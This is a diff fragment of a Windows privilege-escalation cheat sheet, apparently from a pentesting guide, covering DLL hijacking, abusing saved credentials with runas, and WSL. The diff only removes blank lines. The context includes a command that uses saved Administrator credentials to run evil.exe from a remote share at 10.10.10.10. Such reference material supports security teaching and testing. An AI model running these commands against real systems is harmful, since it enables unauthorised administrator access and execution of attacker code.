@@ -1,7 +1,6 @@
 # 6. Additional Techniques
 
 #### DLL Hijacking
-
 ```powershell
 # Find missing DLLs with Process Monitor
 # Filter: Result = NAME NOT FOUND, Path ends with .dll
@@ -12,7 +11,6 @@
 ```
 
 #### Runas with Saved Credentials
-
 ```powershell
 # List saved credentials
 cmdkey /list
@@ -23,7 +21,6 @@ runas /savecred /user:WORKGROUP\Administrator "\\10.10.10.10\share\evil.exe"
 ```
 
 #### WSL Exploitation
-
 ```powershell
 # Check for WSL
 wsl whoami
